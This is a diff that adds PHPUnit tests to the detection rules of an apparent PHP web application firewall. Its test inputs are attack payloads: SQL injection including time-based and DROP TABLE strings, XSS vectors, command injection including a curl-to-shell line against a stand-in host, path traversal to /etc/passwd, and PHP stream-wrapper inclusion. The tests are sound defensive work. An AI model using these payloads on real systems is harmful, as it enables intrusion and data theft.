@@ -134,4 +134,94 @@ class DetectionRulesTest extends TestCase
 
         $this->assertFalse($rule->check('%3Cscript%3Ealert(1)%3C%2Fscript%3E', 'q')['matched']);
     }
+
+    public function testSqlInjectionDetectsCommentObfuscationAndTimeBasedPayloads(): void
+    {
+        $rule = new SqlInjectionRule();
+
+        $this->assertTrue($rule->check("1'/**/OR/**/1=1--", 'q')['matched']);
+        $this->assertTrue($rule->check("1' /*!50000UNION*/ SELECT 1,2,3--", 'q')['matched']);
+        $this->assertTrue($rule->check("1' AND 1=(SELECT 1 FROM (SELECT SLEEP(5))x)--", 'q')['matched']);
+        $this->assertTrue($rule->check("1'; WAITFOR DELAY '0:0:5'--", 'q')['matched']);
+        $this->assertTrue($rule->check("1' UNION ALL SELECT NULL,CHAR(65),CONCAT(0x41,0x42)--", 'q')['matched']);
+        $this->assertTrue($rule->check("1' AND extractvalue(1,concat(0x7e,version()))--", 'q')['matched']);
+        $this->assertTrue($rule->check("1' OR 'x'='x", 'q')['matched']);
+        $this->assertTrue($rule->check("1'; DROP TABLE users--", 'q')['matched']);
+    }
+
+    public function testSqlInjectionStillIgnoresLegitimateSqlDocumentation(): void
+    {
+        $rule = new SqlInjectionRule();
+
+        $this->assertFalse($rule->check('The ORDER BY clause sorts rows', 'comment')['matched']);
+        $this->assertFalse($rule->check('Use CASE WHEN for conditional expressions', 'comment')['matched']);
+    }
+
+    public function testXssDetectsModernEventHandlersAndDangerousUris(): void
+    {
+        $rule = new XssRule();
+
+        $this->assertTrue($rule->check('<svg/onload=alert(1)>', 'x')['matched']);
+        $this->assertTrue($rule->check('<a href="javascript:alert(1)">x</a>', 'x')['matched']);
+        $this->assertTrue($rule->check('<iframe srcdoc="<script>alert(1)</script>">', 'x')['matched']);
+        $this->assertTrue($rule->check('<body onload="alert(document.cookie)">', 'x')['matched']);
+        $this->assertTrue($rule->check('data:text/html,<script>alert(1)</script>', 'x')['matched']);
+    }
+
+    public function testXssDoesNotFlagProseAboutJavascriptOrEvents(): void
+    {
+        $rule = new XssRule();
+
+        $this->assertFalse($rule->check('Please enable JavaScript: see the manual', 'comment')['matched']);
+        $this->assertFalse($rule->check('The onerror event is documented here', 'comment')['matched']);
+    }
+
+    public function testCommandInjectionDetectsSeparatorsSubshellsAndWindowsShells(): void
+    {
+        $rule = new CommandInjectionRule();
+
+        $this->assertTrue($rule->check("test\nid", 'input')['matched']);
+        $this->assertTrue($rule->check('test; /bin/sh -c id', 'input')['matched']);
+        $this->assertTrue($rule->check('$(whoami)', 'input')['matched']);
+        $this->assertTrue($rule->check('${IFS}cat${IFS}/etc/passwd', 'input')['matched']);
+        $this->assertTrue($rule->check('powershell.exe -c whoami', 'input')['matched']);
+        $this->assertTrue($rule->check('curl http://evil.example/x.sh | sh', 'input')['matched']);
+    }
+
+    public function testCommandInjectionIgnoresProseAboutShells(): void
+    {
+        $rule = new CommandInjectionRule();
+
+        $this->assertFalse($rule->check('The shell script is documented', 'comment')['matched']);
+    }
+
+    public function testPathTraversalDetectsEncodedAndSensitiveTargets(): void
+    {
+        $rule = new PathTraversalRule();
+
+        $this->assertTrue($rule->check('....//....//etc/passwd', 'file')['matched']);
+        $this->assertTrue($rule->check('/proc/self/environ', 'file')['matched']);
+        $this->assertTrue($rule->check('/var/www/.htaccess', 'file')['matched']);
+        $this->assertTrue($rule->check('..%2f..%2fetc%2fpasswd', 'file')['matched']);
+        $this->assertTrue($rule->check('..\\..\\windows\\win.ini', 'file')['matched']);
+    }
+
+    public function testFileInclusionDetectsAllStreamWrappers(): void
+    {
+        $rule = new FileInclusionRule();
+
+        $this->assertTrue($rule->check('data://text/plain;base64,PD9waHA=', 'page')['matched']);
+        $this->assertTrue($rule->check('expect://id', 'page')['matched']);
+        $this->assertTrue($rule->check('phar://uploads/evil.phar', 'page')['matched']);
+        $this->assertTrue($rule->check('zip://archive.zip#file', 'page')['matched']);
+        $this->assertFalse($rule->check('The package includes a data file', 'page')['matched']);
+    }
+
+    public function testSuspiciousHeaderDetectsMoreScanners(): void
+    {
+        $rule = new SuspiciousHeaderRule();
+
+        $this->assertTrue($rule->check('Mozilla/5.0 (compatible; Nuclei)', 'User-Agent')['matched']);
+        $this->assertTrue($rule->check('ffuf/2.1.0', 'User-Agent')['matched']);
+    }
 }
